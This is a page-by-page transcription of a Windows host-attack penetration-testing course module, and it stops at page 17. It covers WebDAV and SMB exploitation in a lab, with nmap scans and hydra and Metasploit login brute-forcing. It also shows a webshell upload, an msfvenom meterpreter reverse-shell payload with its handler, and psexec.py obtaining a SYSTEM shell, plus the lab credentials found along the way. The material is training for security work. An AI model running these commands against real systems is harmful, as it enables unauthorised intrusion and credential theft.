@@ -1,0 +1,3511 @@
+CONTENT OF module4.1.1.pdf — PAGE BY PAGE
+=========================================
+
+Source file : /Users/aniketpandey/Desktop/ejpt/originals/module4.1.1.pdf
+PDF title   : 4.1.1-Host & Network Penetration Testing: System/Host Based
+              Attacks(windows)
+TOTAL PAGES : 72
+SCREENSHOTS : 146 (every one reproduced below)
+
+These are the contents of this PDF, per page, taken from all the screenshot
+images attached in this PDF (PAGE 1 ... PAGE 72). Every page is covered and no
+slide, section, bullet, table, command or output is skipped.
+
+- The screenshots are frames from the instructor's video recordings: lecture
+  slides (with the presenter's camera feed on the left) and terminal/desktop
+  captures.
+- Text that was cut off, hidden or misspelled in a screenshot has been
+  restored/corrected in the copy below. Slide typos are also fixed (each one is
+  listed at the end of this header).
+- Only content that carries the lesson is kept. Omitted as clutter: the
+  "my.ine.com - To exit full screen" player bar and video timestamps, browser
+  tabs/URL bars/bookmarks, terminal window title bars and tab strips, desktop
+  taskbars/panel icons, progress-bar fill such as davtest's "2K ... OK" ruler
+  lines, and the "INE - EXPERTS AT MAKING YOU AN EXPERT" branding.
+- Terminal output is reproduced as displayed. Where a screenshot starts or ends
+  in the middle of output, that is marked in place.
+- Coloured terminal text was re-read with the red channel separated, because
+  plain grayscale OCR drops coloured prompts and status lines.
+
+CORRECTIONS AND FIXES APPLIED TO THE COPY BELOW
+-----------------------------------------------
+- p3  "market share >=/0%"                  -> "market share >=70%"
+- p3  "MSO8-067(Conflicker)"                -> "MS08-067 (Conficker)"
+- p4  "VWVindows"                           -> "Windows"
+- p4  "nformation disclosure"               -> "Information disclosure"
+- p5  WinRM ports printed "5986/443"        -> "5985/5986" (WinRM default ports)
+- p5  "RDP(Remote Desktop Protocol)"        -> "RDP (Remote Desktop Protocol)"
+- p6  IIS extension list "asp/.aSPpx/.config/.php" -> ".asp / .aspx / .config / .php"
+- p8  "Host is up (@.0029s latency)"        -> "Host is up (0.0029s latency)"
+- p8  "Os from scanner time"                -> "0s from scanner time"
+- p9  "Host is up (@.0032s latency)"        -> "Host is up (0.0032s latency)"
+- p9  "EXEC isp FAIL"                       -> "EXEC jsp FAIL"
+- p9  davtest "2K 2K OK ..." progress rulers removed (they are a progress bar,
+      not output)
+- p9  "--Script=http-enum"                 -> "--script=http-enum"
+- p10 msfvenom redirect target is cut by the window edge ("> shel") -> shell.asp
+- p15 "OSs: Windows" in the nmap Service Info line kept as printed
+- p20 "httos://github.com/..."              -> "https://github.com/..."
+- p22 "Microsoft Witdows RPC"              -> "Microsoft Windows RPC"
+- p22 nmap stats "@" characters             -> "0" (0 hosts completed)
+- p25 "use Q"                              -> "use 0" (the resulting prompt is
+      auxiliary/scanner/rdp/cve_2019_0708_bluekeep)
+- p28 "Registered Owner: Ec2"              -> "EC2"
+- p29 "set PASS FILE"                      -> "set PASS_FILE"; "metasploit—framework"
+      -> "metasploit-framework"
+- p33 "ms10_992_schelevator"               -> "ms10_092_schelevator"
+- p37 "@hfireOx" / "VACME" / "AuteElevate" -> "@hfire0x" / "UACME" / "AutoElevate"
+- p44 "SelmpersonatePrivilege"             -> "SeImpersonatePrivilege"
+- p54 "LMis" / "LMhashing"                 -> "LM is" / "LM hashing"
+- p56 "C\Windows\Panther\..."             -> "C:\Windows\Panther\..."
+- p67 SysKey printed with a leading comma  -> dropped (the byte string is the key)
+- p67/p71 the shortened Local SID is printed in full (S-1-5-21-3688751335-
+      3073641799-161370460); on the frames the tail runs off the window edge
+- p69 the LSA secret values are printed once (page 67) instead of being repeated
+      verbatim; the frame prints the same values again
+- p71/p72 student hash "bd4calfb.../...al" -> "bd4ca1fb.../...ca1",
+      WDAGUtilityAccount hash "...ca1" (hex digits checked against the pixels)
+- p72 "e3c61la68..."                      -> "e3c61a68..." (hex digit "1" -> "a")
+- The long byte dumps on p67/p68 (LSA secrets, Kerberos keys) were normalised
+      only where OCR confused 0/O, 1/l/i and broke a hex group across a space.
+- p34 / p37 / p41 the GitHub web UI (navigation, star/fork/watch counters, buttons)
+      is dropped; the repository path, file name, commit and the URLs/code on the
+      page are kept.
+- p17 shell tab-completion echoes ("pserve3  psexec.py") are dropped.
+
+
+PAGE 1
+======
+
+[1] COURSE TOPIC / OVERVIEW
+
+Course Topic
+Overview
+
+  • Introduction To System/Host Based Attacks
+  • Overview Of Windows Vulnerabilities
+  • Exploiting Windows Vulnerabilities
+  • Windows Privilege Escalation
+  • Windows File System Vulnerabilities
+  • Windows Credential Dumping
+  • Windows Lateral Movement
+  • Overview Of Linux Vulnerabilities
+  • Exploiting Linux Vulnerabilities
+  • Linux Privilege Escalation
+  • Linux File System Vulnerabilities
+  • Linux Credential Dumping
+
+
+PAGE 2
+======
+
+[1] WHAT ARE SYSTEM/HOST BASED ATTACKS?
+
+  • System/Host based attacks are attacks that are targeted towards a specific
+    system or host running a specific operating system, for example, Windows or
+    Linux.
+
+  • Network services are not the only attack vector that can be targeted during
+    a penetration test.
+
+  • System/Host based attacks usually come in to play after you have gained
+    access to a target network, whereby, you will be required to exploit
+    servers, workstations or laptops on the internal network.
+
+[2] SYSTEM/HOST BASED ATTACKS
+
+  • System/Host based attacks are primarily focused on exploiting inherent
+    vulnerabilities on the target OS.
+
+  • Unlike network based attacks, host based attacks are much more specialized
+    and require an understanding of the target operating system and the
+    vulnerabilities that affect said operating systems.
+
+  • System/Host based attacks involve exploiting misconfigurations and inherent
+    vulnerabilities within the target OS.
+
+  • In this course, we will primarily be focusing on Windows and Linux
+    vulnerabilities and how they can be exploited.
+
+
+PAGE 3
+======
+
+[1] A BRIEF HISTORY OF WINDOWS VULNERABILITIES
+
+  • Microsoft Windows is the dominant operating system worldwide with a market
+    share >=70% as of 2021.
+
+  • The popularity and deployment of Windows by individuals and companies makes
+    it a prime target for attackers given the threat surface.
+
+  • Over the last 15 years, Windows has had its fair share of severe
+    vulnerabilities, ranging from MS08-067 (Conficker) to MS17-010
+    (EternalBlue).
+
+  • Given the popularity of Windows, most of these vulnerabilities have publicly
+    accessible exploit code making them relatively straightforward to exploit.
+
+[2] WINDOWS VULNERABILITIES
+
+Microsoft Windows has various OS versions and releases which makes the threat
+surface fragmented in terms of vulnerabilities. For example, vulnerabilities
+that exist in Windows 7 are not present in Windows 10.
+
+Regardless of the various versions and releases, all Windows OS's share a
+likeness given the development model and philosophy:
+
+  • Windows OS's have been developed in the C programming language, making them
+    vulnerable to buffer overflows, arbitrary code execution etc.
+
+  • By default, Windows is not configured to run securely and require a
+    proactive implementation of security practices in order to configure Windows
+    to run securely.
+
+  • Newly discovered vulnerabilities are not immediately patched by Microsoft
+    and given the fragmented nature of Windows, many systems are left unpatched.
+
+
+PAGE 4
+======
+
+[1] WINDOWS VULNERABILITIES
+
+  • The frequent releases of new versions of Windows is also a contributing
+    factor to exploitation, as many companies take a substantial length of time
+    to upgrade their systems to the latest version of Windows and opt to use
+    older versions that may be affected by an increasing number of
+    vulnerabilities.
+
+  • In addition to inherent vulnerabilities, Windows is also vulnerable to cross
+    platform vulnerabilities, for example SQL injection attacks.
+
+  • Systems/hosts running Windows are also vulnerable to physical attacks like;
+    theft, malicious peripheral devices etc.
+
+[2] TYPES OF WINDOWS VULNERABILITIES
+
+  • Information disclosure - Vulnerability that allows an attacker to access
+    confidential data.
+
+  • Buffer overflows - Caused by a programming error, allows attackers to write
+    data to a buffer and overrun the allocated buffer, consequently writing data
+    to allocated memory addresses.
+
+  • Remote code execution - Vulnerability that allows an attacker to remotely
+    execute code on the target system.
+
+  • Privilege escalation - Vulnerability that allows an attacker to elevate
+    their privileges after initial compromise.
+
+  • Denial of Service (DOS) - Vulnerability that allows an attacker to consume a
+    system/host's resources (CPU, RAM, Network etc) consequently preventing the
+    system from functioning normally.
+
+
+PAGE 5
+======
+
+[1] FREQUENTLY EXPLOITED WINDOWS SERVICES
+
+  • Microsoft Windows has various native services and protocols that can be
+    configured to run on a host.
+
+  • These services provide an attacker with an access vector that they can
+    utilize to gain access to a target host.
+
+  • Having a good understanding of what these services are, how they work and
+    their potential vulnerabilities is a vitally important skill to have as a
+    penetration tester.
+
+[2] FREQUENTLY EXPLOITED WINDOWS SERVICES
+
++------------------------------+------------------+----------------------------------+
+| Protocol/Service             | Ports            | Purpose                          |
++------------------------------+------------------+----------------------------------+
+| Microsoft IIS (Internet      | TCP ports 80/443 | Proprietary web server software   |
+| Information Services)        |                  | developed by Microsoft that runs  |
+|                              |                  | on Windows.                       |
++------------------------------+------------------+----------------------------------+
+| WebDAV (Web Distributed      | TCP ports 80/443 | HTTP extension that allows        |
+| Authoring & Versioning)      |                  | clients to update, delete, move   |
+|                              |                  | and copy files on a web server.   |
+|                              |                  | WebDAV is used to enable a web    |
+|                              |                  | server to act as a file server.   |
++------------------------------+------------------+----------------------------------+
+| SMB/CIFS (Server Message     | TCP port 445     | Network file sharing protocol     |
+| Block Protocol)              |                  | that is used to facilitate the    |
+|                              |                  | sharing of files and peripherals  |
+|                              |                  | between computers on a local      |
+|                              |                  | network (LAN).                    |
++------------------------------+------------------+----------------------------------+
+| RDP (Remote Desktop          | TCP port 3389    | Proprietary GUI remote access     |
+| Protocol)                    |                  | protocol developed by Microsoft   |
+|                              |                  | and is used to remotely           |
+|                              |                  | authenticate and interact with a  |
+|                              |                  | Windows system.                   |
++------------------------------+------------------+----------------------------------+
+| WinRM (Windows Remote        | TCP ports        | Windows remote management         |
+| Management Protocol)         | 5985/5986        | protocol that can be used to      |
+|                              |                  | facilitate remote access with     |
+|                              |                  | Windows systems.                  |
++------------------------------+------------------+----------------------------------+
+
+
+PAGE 6
+======
+
+[1] MICROSOFT IIS
+
+  • IIS (Internet Information Services) is a proprietary extensible web server
+    software developed by Microsoft for use with the Windows NT family.
+
+  • It can be used to host websites/web apps and provides administrators with a
+    robust GUI for managing websites.
+
+  • IIS can be used to host both static and dynamic web pages developed in
+    ASP.NET and PHP.
+
+  • Typically configured to run on ports 80/443.
+
+  • Supported executable file extensions:
+
+      - .asp
+      - .aspx
+      - .config
+      - .php
+
+[2] WEBDAV
+
+  • WebDAV (Web-based Distributed Authoring and Versioning) is a set of
+    extensions to the HTTP protocol which allow users to collaboratively edit
+    and manage files on remote web servers.
+
+  • WebDAV essentially enables a web server to function as a file server for
+    collaborative authoring.
+
+  • WebDAV runs on top Microsoft IIS on ports 80/443.
+
+  • In order to connect to a WebDAV server, you will need to provide legitimate
+    credentials. This is because WebDAV implements authentication in the form of
+    a username and password.
+
+
+PAGE 7
+======
+
+[1] WEBDAV EXPLOITATION
+
+  • The first step of the exploitation process will involve identifying whether
+    WebDAV has been configured to run on the IIS web server.
+
+  • We can perform a brute-force attack on the WebDAV server in order to
+    identify legitimate credentials that we can use for authentication.
+
+  • After obtaining legitimate credentials, we can authenticate with the WebDAV
+    server and upload a malicious .asp payload that can be used to execute
+    arbitrary commands or obtain a reverse shell on the target.
+
+[2] TOOLS
+
+  • davtest - Used to scan, authenticate and exploit a WebDAV server.
+
+      - Pre-installed on most offensive penetration testing distributions like
+        Kali and Parrot OS.
+
+  • cadaver - cadaver supports file upload, download, on-screen display,
+    in-place editing, namespace operations (move/copy), collection creation and
+    deletion, property manipulation, and resource locking on WebDAV servers.
+
+      - Pre-installed on most offensive penetration testing distributions like
+        Kali and Parrot OS.
+
+Note: All techniques demonstrated in this course are performed on Kali Linux.
+
+
+PAGE 8
+======
+
+[1] (terminal — nmap scan of the WebDAV target; the frame starts in the middle of
+    the output, the command line itself is not visible)
+
+Nmap scan report for 10.2.17.124
+Host is up (0.0029s latency).
+Not shown: 994 closed ports
+PORT     STATE SERVICE     VERSION
+80/tcp   open  http        Microsoft IIS httpd 10.0
+| http-methods:
+|_  Potentially risky methods: TRACE COPY PROPFIND LOCK UNLOCK PROPPATCH MKCOL PUT DELETE MOVE
+|_http-server-header: Microsoft-IIS/10.0
+|_http-title: Did not follow redirect to /Default.aspx
+| http-webdav-scan:
+|   Server Type: Microsoft-IIS/10.0
+|   WebDAV type: Unknown
+|   Allowed Methods: OPTIONS, TRACE, GET, HEAD, POST, COPY, PROPFIND, LOCK, UNLOCK
+|   Public Options: OPTIONS, TRACE, GET, HEAD, POST, PROPFIND, PROPPATCH, MKCOL, PUT, DELETE, COPY, MOVE, LOCK, UNLOCK
+|_  Server Date: Fri, 24 Dec 2021 01:12:51 GMT
+135/tcp  open  msrpc       Microsoft Windows RPC
+139/tcp  open  netbios-ssn Microsoft Windows netbios-ssn
+445/tcp  open  microsoft-ds?
+
+[2] (same terminal, scrolled down; the 445/tcp line repeats at the top of this
+    frame and is not duplicated here)
+
+3306/tcp open  mysql       MySQL (unauthorized)
+3389/tcp open  ms-wbt-server Microsoft Terminal Services
+| rdp-ntlm-info:
+|   Target_Name: DOTNETGOAT
+|   NetBIOS_Domain_Name: DOTNETGOAT
+|   NetBIOS_Computer_Name: DOTNETGOAT
+|   DNS_Domain_Name: DotNetGoat
+|   DNS_Computer_Name: DotNetGoat
+|   Product_Version: 10.0.17763
+|   System_Time: 2021-12-24T01:12:51+00:00
+| ssl-cert: Subject: commonName=DotNetGoat
+|   Not valid before: 2021-12-23T01:10:01
+|_  Not valid after: 2022-06-24T01:10:01
+|_ssl-date: 2021-12-24T01:13:00+00:00; 0s from scanner time.
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-security-mode:
+|   2.02:
+|_  Message signing enabled but not required
+| smb2-time:
+|   date: 2021-12-24T01:12:53
+|_  start_date: N/A
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 24.08 seconds
+root@attackdefense:~#
+
+
+PAGE 9
+======
+
+[1] (terminal)
+
+root@attackdefense:~# nmap -sV -p 80 --script=http-enum 10.2.17.124
+Starting Nmap 7.91 ( https://nmap.org ) at 2021-12-24 06:44 IST
+Nmap scan report for 10.2.17.124
+Host is up (0.0032s latency).
+PORT   STATE SERVICE VERSION
+80/tcp open  http    Microsoft IIS httpd 10.0
+| http-enum:
+|_  /webdav/: Potentially interesting folder (401 Unauthorized)
+|_http-server-header: Microsoft-IIS/10.0
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 19.34 seconds
+root@attackdefense:~#
+
+[2] (terminal — WebDAV login brute-force, no valid password found)
+
+root@attackdefense:~# hydra -L /usr/share/wordlists/metasploit/common_users.txt -P /usr/share/wordlists/metasploit/common_passwords.txt 10.2.17.124 http-get /webdav/
+Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2021-12-24 06:48:57
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 400 login tries (1:8/p:50), ~25 tries per task
+[DATA] attacking http-get://10.2.17.124:80/webdav/
+1 of 1 target completed, 0 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2021-12-24 06:49:00
+root@attackdefense:~#
+
+[3] (terminal — davtest, unauthenticated first, then with credentials)
+
+root@attackdefense:~# davtest -url http://10.2.17.124/webdav
+Testing DAV connection
+OPEN FAIL: http://10.2.17.124/webdav Unauthorized. Basic realm="10.2.17.124"
+root@attackdefense:~# davtest -auth bob:password_123321 -url http://10.2.17.124/webdav
+Testing DAV connection
+OPEN SUCCEED: http://10.2.17.124/webdav
+NOTE Random string for this session: U3tigmD3SFfZz
+Creating directory
+MKCOL SUCCEED: Created http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz
+Sending test files
+PUT txt SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.txt
+PUT jsp SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.jsp
+PUT aspx SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.aspx
+PUT asp SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.asp
+PUT pl SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.pl
+PUT jhtml SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.jhtml
+PUT cgi SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.cgi
+PUT cfm SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.cfm
+PUT html SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.html
+PUT shtml SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.shtml
+PUT php SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.php
+Checking for test file execution
+EXEC txt SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.txt
+EXEC jsp FAIL
+[screenshot ends here — the rest of the davtest results are not in this frame]
+
+
+PAGE 10
+======
+
+[1] (terminal — cadaver help, then session on /webdav/, listing and webshell upload)
+
+root@attackdefense:~# cadaver
+Terminated by signal 2.
+root@attackdefense:~# cadaver --help
+Usage: cadaver [OPTIONS] http://hostname[:port]/path
+        Port defaults to 80, path defaults to '/'
+Options:
+ -t, --tolerant                    Allow cd/open into non-WebDAV enabled collection.
+ -r, --rcfile=FILE                 Read script from FILE instead of ~/.cadaverrc.
+ -p, --proxy=PROXY[:PORT]          Use proxy host PROXY and optional proxy port PORT.
+ -V, --version                     Display version information.
+ -h, --help                        Display this help message.
+
+Please send bug reports and feature requests to <cadaver@webdav.org>
+root@attackdefense:~# cadaver http://10.2.17.124/webdav
+Authentication required for 10.2.17.124 on server '10.2.17.124':
+Username: bob
+Password:
+dav:/webdav/> ls
+Listing collection '/webdav/': succeeded.
+Coll:   DavTestDir_U3tigmD3SFfZz          0  Dec 24 06:52
+        AttackDefense.txt                13  Jan  2  2021
+        web.config                      168  Jan  2  2021
+dav:/webdav/> put /usr/share/webshells/asp/webshell.asp
+Uploading /usr/share/webshells/asp/webshell.asp to `/webdav/webshell.asp':
+Progress: 100.0% of 1362 bytes  succeeded.
+dav:/webdav/>
+
+[2] (terminal — msfvenom building the .asp reverse-shell payload)
+
+root@attackdefense:~# msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.10.5.2 LPORT=1234 -f asp > shell.asp
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x86 from the payload
+No encoder specified, outputting raw payload
+Payload size: 354 bytes
+Final size of asp file: 38685 bytes
+root@attackdefense:~#
+
+[3] (terminal — multi/handler listener options)
+
+msf6 > use multi/handler
+Using configured payload generic/shell_reverse_tcp
+msf6 exploit(multi/handler) > set payload windows/meterpreter/reverse_tcp
+payload => windows/meterpreter/reverse_tcp
+msf6 exploit(multi/handler) > show options
+
+Module options (exploit/multi/handler):
+
+   Name  Current Setting  Required  Description
+   ----  ---------------  --------  -----------
+
+Payload options (windows/meterpreter/reverse_tcp):
+
+   Name      Current Setting  Required  Description
+   ----      ---------------  --------  -----------
+   EXITFUNC  process          yes       Exit technique (Accepted: '', seh, thread, process, none)
+   LHOST                       yes       The listen address (an interface may be specified)
+   LPORT     4444             yes       The listen port
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   Wildcard Target
+
+
+PAGE 11
+======
+
+[1] (terminal — handler started, session 1 opened)
+
+msf6 exploit(multi/handler) > set LHOST 10.10.5.2
+LHOST => 10.10.5.2
+msf6 exploit(multi/handler) > set LPORT 1234
+LPORT => 1234
+msf6 exploit(multi/handler) > run
+
+[*] Started reverse TCP handler on 10.10.5.2:1234
+[*] Sending stage (175174 bytes) to 10.2.30.233
+[*] Meterpreter session 1 opened (10.10.5.2:1234 -> 10.2.30.233:49752) at 2021-12-24 07:40:56 +0530
+
+[2] (terminal — searching msf for IIS upload modules)
+
+msf6 exploit(multi/handler) > search iis upload
+
+Matching Modules
+================
+
+   #  Name                                                          Disclosure Date  Rank       Check  Description
+   -  ----                                                          ---------------  ----       -----  -----------
+   0  exploit/windows/scada/advantech_webaccess_dashboard_file_upload 2016-02-05      excellent  Yes    Advantech WebAccess Dashboard Viewer uploadImageCommon Arbitrary File Upload
+   1  exploit/windows/iis/iis_webdav_upload_asp                    2004-12-31       excellent  No     Microsoft IIS WebDAV Write Access Code Execution
+   2  exploit/windows/http/umbraco_upload_aspx                     2012-06-28       excellent  No     Umbraco CMS Remote Command Execution
+
+Interact with a module by name or index. For example info 2, use 2 or use exploit/windows/http/umbraco_upload_aspx
+
+
+PAGE 12
+======
+
+[1] (terminal — iis_webdav_upload_asp options, starting mid-table; then credentials
+    are set)
+
+        RHOSTS         yes     The target host(s), range CIDR identifier, or hosts file with syntax 'file:<path>'
+        RPORT          80      yes  The target port (TCP)
+        SSL            false   no   Negotiate SSL/TLS for outgoing connections
+        VHOST                  no   HTTP server virtual host
+
+Payload options (windows/meterpreter/reverse_tcp):
+
+        Name      Current Setting  Required  Description
+        ----      ---------------  --------  -----------
+        EXITFUNC  process          yes       Exit technique (Accepted: '', seh, thread, process, none)
+        LHOST     10.10.5.2         yes       The listen address (an interface may be specified)
+        LPORT     4444             yes       The listen port
+
+Exploit target:
+
+        Id  Name
+        --  ----
+        0   Automatic
+
+msf6 exploit(windows/iis/iis_webdav_upload_asp) > set HttpUsername bob
+HttpUsername => bob
+msf6 exploit(windows/iis/iis_webdav_upload_asp) > set HttpPassword password_123321
+HttpPassword => password_123321
+
+[2] (same terminal, scrolled; the payload options above repeat at the top of this
+    frame and are not duplicated here)
+
+msf6 exploit(windows/iis/iis_webdav_upload_asp) > set RHOSTS 10.2.30.233
+RHOSTS => 10.2.30.233
+msf6 exploit(windows/iis/iis_webdav_upload_asp) > set PATH /webdav/metasploit.asp
+PATH => /webdav/metasploit.asp
+msf6 exploit(windows/iis/iis_webdav_upload_asp) > exploit
+
+[*] Started reverse TCP handler on 10.10.5.2:4444
+[*] Checking /webdav/metasploit.asp
+[*] Uploading 611005 bytes to /webdav/metasploit.txt...
+[*] Moving /webdav/metasploit.txt to /webdav/metasploit.asp...
+[*] Executing /webdav/metasploit.asp...
+[*] Deleting /webdav/metasploit.asp (this doesn't always work)...
+[*] Sending stage (175174 bytes) to 10.2.30.233
+[*] Meterpreter session 2 opened (10.10.5.2:4444 -> 10.2.30.233:49776) at 2021-12-24 07:47:42 +0530
+
+meterpreter >
+
+
+PAGE 13
+======
+
+[1] SMB
+
+  • SMB (Server Message Block) is a network file sharing protocol that is used to
+    facilitate the sharing of files and peripherals (printers and serial ports)
+    between computers on a local network (LAN).
+
+  • SMB uses port 445 (TCP). However, originally, SMB ran on top of NetBIOS using
+    port 139.
+
+  • SAMBA is the open source Linux implementation of SMB, and allows Windows
+    systems to access Linux shares and devices.
+
+[2] SMB AUTHENTICATION
+
+  • The SMB protocol utilizes two levels of authentication, namely:
+
+      - User Authentication
+      - Share Authentication
+
+  • User authentication - Users must provide a username and password in order to
+    authenticate with the SMB server in order to access a share.
+
+  • Share authentication - Users must provide a password in order to access
+    restricted share.
+
+Note: Both of these authentication levels utilize a challenge response
+authentication system.
+
+
+PAGE 14
+======
+
+[1] SMB AUTHENTICATION (diagram)
+
+        Client                                                        Server
+
+               ─────────────────────────────────────────────>
+                          Authentication Request
+
+               <─────────────────────────────────────────────
+                      Encrypt string with user's hash
+
+               ─────────────────────────────────────────────>
+                           Encrypted string
+
+               <─────────────────────────────────────────────
+                             Access Granted
+
+[2] PSEXEC
+
+  • PsExec is a lightweight telnet-replacement developed by Microsoft that allows
+    you execute processes on remote windows systems using any user's credentials.
+
+  • PsExec authentication is performed via SMB.
+
+  • We can use the PsExec utility to authenticate with the target system
+    legitimately and run arbitrary commands or launch a remote command prompt.
+
+  • It is very similar to RDP, however, instead of controlling the remote system
+    via GUI, commands are sent via CMD.
+
+
+PAGE 15
+======
+
+[1] SMB EXPLOITATION WITH PSEXEC
+
+  • In order to utilize PsExec to gain access to a Windows target, we will need to
+    identify legitimate user accounts and their respective passwords or password
+    hashes.
+
+  • This can be done by leveraging various tools and techniques, however, the most
+    common technique will involve performing an SMB login brute-force attack.
+
+  • We can narrow down our brute-force attack to only include common Windows user
+    accounts like:
+
+      - Administrator
+
+  • After we have obtained a legitimate user account and password, we can use the
+    credentials to authenticate with the target system via PsExec and execute
+    arbitrary system commands or obtain a reverse shell.
+
+[2] (terminal — nmap service scan of the SMB target)
+
+root@attackdefense:~# nmap -sV -sC 10.2.24.221
+Starting Nmap 7.70 ( https://nmap.org ) at 2021-12-25 02:06 IST
+Nmap scan report for 10.2.24.221
+Host is up (0.0031s latency).
+Not shown: 996 closed ports
+PORT     STATE SERVICE       VERSION
+135/tcp  open  msrpc         Microsoft Windows RPC
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+445/tcp  open  microsoft-ds?
+3389/tcp open  ms-wbt-server Microsoft Terminal Services
+| ssl-cert: Subject: commonName=EC2AMAZ-408S766
+| Not valid before: 2021-12-23T20:34:23
+| Not valid after: 2022-06-24T20:34:23
+|_ssl-date: 2021-12-24T20:36:33+00:00; -1s from scanner time.
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-security-mode:
+|   2.02:
+|_  Message signing enabled but not required
+| smb2-time:
+|   date: 2021-12-25 02:06:36
+|_  start_date: 2021-12-25 02:04:22
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 21.07 seconds
+root@attackdefense:~#
+
+
+PAGE 16
+======
+
+[1] (terminal — database service started and msfconsole launched)
+
+root@attackdefense:~# service postgresql start && msfconsole
+Starting PostgreSQL 12 database server: main.
+[*] Starting the Metasploit Framework console...
+[screenshot ends here]
+
+[2] (terminal — smb_login module selected)
+
+msf5 > search smb_login
+
+Matching Modules
+================
+
+   #  Name                             Disclosure Date  Rank    Check  Description
+   -  ----                             ---------------  ----    -----  -----------
+   0  auxiliary/scanner/smb/smb_login  normal   No     SMB Login Check Scanner
+
+msf5 > use auxiliary/scanner/smb/smb_login
+msf5 auxiliary(scanner/smb/smb_login) > show options
+[screenshot ends here — the options table is below the frame]
+
+[3] (terminal — wordlist and target set)
+
+msf5 auxiliary(scanner/smb/smb_login) > set USER_FILE /usr/share/metasploit-framework/data/wordlists/common_users.txt
+USER_FILE => /usr/share/metasploit-framework/data/wordlists/common_users.txt
+msf5 auxiliary(scanner/smb/smb_login) > set PASS_FILE /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
+PASS_FILE => /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
+msf5 auxiliary(scanner/smb/smb_login) > set RHOSTS 10.2.24.221
+RHOSTS => 10.2.24.221
+
+[4] (terminal — brute-force run, four valid SMB credentials)
+
+msf5 auxiliary(scanner/smb/smb_login) > set VERBOSE false
+VERBOSE => false
+msf5 auxiliary(scanner/smb/smb_login) > run
+
+[+] 10.2.24.221:445 - 10.2.24.221:445 - Success: '.\sysadmin:samantha'
+[+] 10.2.24.221:445 - 10.2.24.221:445 - Success: '.\demo:victoria'
+[+] 10.2.24.221:445 - 10.2.24.221:445 - Success: '.\auditor:elizabeth'
+[+] 10.2.24.221:445 - 10.2.24.221:445 - Success: '.\administrator:qwertyuiop' Administrator
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+
+
+PAGE 17
+======
+
+[1] (terminal — psexec.py: failed logon, then successful SYSTEM shell)
+
+root@attackdefense:~# psexec.py Administrator@10.2.24.221 cmd.exe
+Impacket v0.9.22.dev1+20200929.152157.fe642b24 - Copyright 2020 SecureAuth Corporation
+
+Password:
+[-] SMB SessionError: STATUS_LOGON_FAILURE(The attempted logon is invalid. This is either due to a bad username or authentication information.)
+
+root@attackdefense:~# psexec.py Administrator@10.2.24.221 cmd.exe
+Impacket v0.9.22.dev1+20200929.152157.fe642b24 - Copyright 2020 SecureAuth Corporation
+
+Password:
+[*] Requesting shares on 10.2.24.221.....
+[*] Found writable share ADMIN$
+[*] Uploading file OhctwHQr.exe
+[*] Opening SVCManager on 10.2.24.221.....
+[*] Creating service gsFu on 10.2.24.221.....
+[*] Starting service gsFu.....
+[!] Press help for extra shell commands
+Microsoft Windows [Version 10.0.14393]
+(c) 2016 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32>whoami
+nt authority\system
+
+C:\Windows\system32>
+
+[2] (terminal — msf search for psexec modules)
+
+msf5 auxiliary(scanner/smb/smb_login) > search psexec
+
+Matching Modules
+================
+
+   #   Name                                              Disclosure Date  Rank       Check  Description
+   -   ----                                              ---------------  ----       -----  -----------
+   0   auxiliary/admin/smb/ms17_010_command              2017-03-14       normal     Yes    MS17-010 EternalRomance/EternalSynergy/EternalChampion SMB Remote Windows Command Execution
+   1   auxiliary/admin/smb/psexec_command                                  normal     No     Microsoft Windows Authenticated Administration Utility
+   2   auxiliary/admin/smb/psexec_ntdsgrab                                 normal     No     PsExec NTDS.dit And SYSTEM Hive Download Utility
+   3   auxiliary/scanner/smb/impacket/dcomexec           2018-03-19       normal     No     DCOM Exec
+   4   auxiliary/scanner/smb/impacket/wmiexec            2018-03-19       normal     No     WMI Exec
+   5   auxiliary/scanner/smb/psexec_loggedin_users                        normal     No     Microsoft Windows Authenticated Logged In Users Enumeration
